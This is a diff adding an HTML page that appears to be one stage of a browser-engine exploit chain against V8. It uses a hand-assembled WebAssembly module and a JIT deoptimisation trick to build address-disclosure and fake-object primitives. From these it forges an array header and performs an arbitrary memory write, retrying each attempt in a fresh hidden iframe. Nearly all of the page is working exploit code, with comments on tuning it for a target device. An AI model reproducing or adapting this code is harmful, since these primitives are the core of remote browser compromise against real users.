@@ -1,0 +1,229 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T07.2.2 — Memory Write, fresh realm per attempt</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:15px monospace;padding:12px;white-space:pre-wrap}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T07.2.2 - every materialise attempt happens in its own freshly created realm.
+//
+// Background: on the vehicle the FIRST fakeobj on a page succeeds and every
+// later one returns null. T07.2 removed the read probe so the write view is the
+// first fakeobj. T07.2.1 gives each attempt a fresh wasm instance. This page
+// goes further still: each attempt runs inside a brand-new iframe, i.e. a fresh
+// V8 context with its own heap, its own globals and its own WebAssembly module.
+// If the poisoning lives anywhere in the realm rather than in one instance,
+// this is the version that avoids it. The failed realm is thrown away.
+//
+// The whole chain runs inside the realm: addresses, synthetic array, write and
+// the read-back check all refer to objects that realm created itself.
+//
+// Only memory belonging to a string the realm created is modified.
+
+const out = document.getElementById("out");
+const log = (s) => { out.textContent += "\n" + s; };
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+const HARNESS = `
+(function () {
+  "use strict";
+  var W = 90000, ADDR_TRIES = 4, salt = 0, hands = 0, KEEP = [];
+
+  function report(o) { globalThis.__t0722 = o; }
+
+  try {
+    var wb = new Uint8Array([0,97,115,109,1,0,0,0,1,12,3,96,0,0,96,0,1,111,96,0,1,126,2,16,1,3,101,110,118,8,99,97,108,108,98,97,99,107,0,0,3,3,2,1,2,6,11,2,111,1,208,111,11,126,1,66,0,11,7,27,4,5,103,95,114,101,102,3,0,5,103,95,105,54,52,3,1,2,114,114,0,1,2,114,108,0,2,10,15,2,6,0,16,0,35,0,11,6,0,16,0,35,1,11]);
+    var wm = new WebAssembly.Module(wb);
+
+    function newHand() {
+      hands++;
+      var h = { armed: false, ap: null, ex: null };
+      var inst = new WebAssembly.Instance(wm, {
+        env: { callback: function () { if (h.armed) h.ap.deopt = 1; } }
+      });
+      h.ex = inst.exports;
+      KEEP.push(inst);
+      return h;
+    }
+
+    function addrHand(t) {
+      var h = newHand(), ex = h.ex;
+      function A() {} function B() {}
+      Object.defineProperty(A.prototype, "x", { get: ex.rl, configurable: true });
+      Object.defineProperty(B.prototype, "x", { get: ex.rr, configurable: true });
+      var f = eval("(function af_" + (salt++) + "(o){return o.x;})");
+      var i = new A(), r = new B();
+      KEEP.push(A, B, f, i, r);
+      ex.g_ref.value = t;
+      ex.g_i64.value = 43n;
+      h.armed = false; h.ap = B.prototype;
+      for (var k = 0; k < W; k++) { f(i); f(i); f(r); }
+      f(i);
+      h.armed = true;
+      var x = f(r);
+      return typeof x === "bigint" ? x : null;
+    }
+
+    function addrOf(t) {
+      for (var n = 0; n < ADDR_TRIES; n++) {
+        var a = null;
+        try { a = addrHand(t); } catch (e) { a = null; }
+        if (a) return a;
+      }
+      return null;
+    }
+
+    function viewHand(addr) {
+      var h = newHand(), ex = h.ex;
+      function A() {} function B() {}
+      Object.defineProperty(A.prototype, "x", { get: ex.rr, configurable: true });
+      Object.defineProperty(B.prototype, "x", { get: ex.rl, configurable: true });
+      var f = eval("(function mf_" + (salt++) + "(o){return o.x;})");
+      var r = new A(), i = new B();
+      KEEP.push(A, B, f, r, i);
+      ex.g_ref.value = { ph: 1 };
+      ex.g_i64.value = addr;
+      h.armed = false; h.ap = B.prototype;
+      for (var k = 0; k < W; k++) { f(r); f(r); f(i); }
+      f(r);
+      h.armed = true;
+      var x = f(i);
+      if ((typeof x === "object" && x !== null) || typeof x === "function") return x;
+      return null;
+    }
+
+    function putPtr(holder, field, P) { holder[field] = Number((P - 1n) >> 1n); }
+
+    var o = {};
+    var R = { f0: o, f1: o, f2: o, f3: o, f4: o, f5: o, f6: o, f7: o, f8: o, f9: o };
+    var STR = "ABCDEFGH";
+    KEEP.push(o, R, STR);
+    var EXPECT = String.fromCharCode(65,66,67,68,69,70,71,72);
+    // Snapshot as numbers, never as a second reference to the same string: the
+    // write mutates the string object in place, so an earlier reference would
+    // read back the corrupted value and the report would look self-contradictory.
+    function codesOf(s) {
+      var a = [];
+      for (var ci = 0; ci < s.length; ci++) a.push(s.charCodeAt(ci));
+      return a;
+    }
+    var before = String.fromCharCode.apply(null, codesOf(STR));
+
+    var Ra = addrOf(R), Sa = addrOf(STR);
+    if (!Ra || !Sa) { report({ code: "addr", hands: hands, before: before }); return; }
+    var Rt = Ra & ~1n, St = Sa & ~1n;
+
+    putPtr(R, "f0", 0x0007185Dn);
+    putPtr(R, "f1", 0x000007BDn);
+    putPtr(R, "f2", ((St + 11n) & 0xffffffffn) | 1n);
+    putPtr(R, "f3", 0x09n);
+
+    var G = null;
+    try { G = viewHand((Rt + 0xcn) | 1n); } catch (e) { G = null; }
+    if (!G) {
+      report({ code: "view", hands: hands, before: before,
+               r: "0x" + Rt.toString(16), s: "0x" + St.toString(16) });
+      return;
+    }
+
+    try { G[0] = 0x31B130; }
+    catch (e) {
+      report({ code: "write", hands: hands, before: before,
+               msg: (e && e.message) || String(e) });
+      return;
+    }
+
+    var after = String(STR);
+    var changed = false;
+    if (typeof after !== "string") changed = true;
+    else if (after.length !== EXPECT.length) changed = true;
+    else { for (var i2 = 0; i2 < EXPECT.length; i2++) { if (after.charCodeAt(i2) !== EXPECT.charCodeAt(i2)) { changed = true; break; } } }
+    var afterText = (typeof after === "string") ? String.fromCharCode.apply(null, codesOf(after)) : String(after);
+
+    report({ code: "done", changed: changed, hands: hands, before: before, after: afterText,
+             r: "0x" + Rt.toString(16), s: "0x" + St.toString(16) });
+  } catch (e) {
+    report({ code: "exc", hands: hands, msg: (e && e.message) || String(e) });
+  }
+})();
+`;
+
+const MAX_ATTEMPTS = 10;
+const TIME_BUDGET_MS = 240000;
+
+// One attempt = one brand-new realm. The realm is destroyed afterwards whether
+// it succeeded or not, so a poisoned context never gets a second chance to fail.
+function attemptInFreshRealm() {
+  const fr = document.createElement("iframe");
+  fr.setAttribute("aria-hidden", "true");
+  fr.setAttribute("style",
+    "position:absolute;left:-20000px;top:0;width:320px;height:240px;border:0");
+  document.body.appendChild(fr);
+  let res = null;
+  try {
+    const w = fr.contentWindow;
+    if (!w) res = { code: "host", msg: "no contentWindow" };
+    else if (typeof w.eval !== "function") res = { code: "host", msg: "no realm eval" };
+    else {
+      w.__t0722 = null;
+      w.eval(HARNESS);
+      res = w.__t0722;
+    }
+  } catch (e) {
+    res = { code: "host", msg: (e && e.message) || String(e) };
+  }
+  try { fr.parentNode.removeChild(fr); } catch (e) {}
+  return res || { code: "empty" };
+}
+
+(async function () {
+  const started = Date.now();
+  let trail = "", attempts = 0, confirmed = false;
+  let last = "", before = "ABCDEFGH", afterSeen = null, hands = 0, lastAddr = "";
+
+  for (let n = 1; n <= MAX_ATTEMPTS && !confirmed; n++) {
+    if (Date.now() - started > TIME_BUDGET_MS) { last = "time budget exhausted"; break; }
+    attempts = n;
+    log("attempt " + n);
+    await sleep(20);
+
+    const r = attemptInFreshRealm();
+    if (r.before) before = r.before;
+    if (r.hands) hands += r.hands;
+    if (r.r) lastAddr = "R=" + r.r + " string=" + r.s;
+
+    if (r.code === "done") {
+      afterSeen = r.after;
+      if (r.changed) { confirmed = true; trail += "*"; }
+      else { trail += "0"; last = "no effect"; }
+    } else if (r.code === "view") {
+      trail += "v"; last = "view unavailable";
+    } else if (r.code === "addr") {
+      trail += "a"; last = "address disclosure unavailable";
+    } else if (r.code === "write") {
+      trail += "w"; last = "write rejected: " + r.msg;
+    } else {
+      trail += "!"; last = r.code + (r.msg ? ": " + r.msg : "");
+    }
+    await sleep(0);
+  }
+
+  log("");
+  log("realms        : " + attempts);
+  log("hands used    : " + hands);
+  log("trail         : " + (trail || "(none)"));
+  if (lastAddr) log("last addrs    : " + lastAddr);
+  if (last && !confirmed) log("last failure  : " + last);
+  log("string before : \"" + before + "\"");
+  log("string after  : " + (afterSeen === null ? "(not reached)" : "\"" + afterSeen + "\""));
+  log("");
+  log(confirmed ? "RESULT: MEMORY WRITE CONFIRMED"
+                : "RESULT: write did not change the target");
+  if (confirmed) {
+    log("  the string's characters were modified through synthetic-object memory access");
+    log("  this happened inside a freshly created realm, first materialise of that realm");
+  }
+})();
+</script>
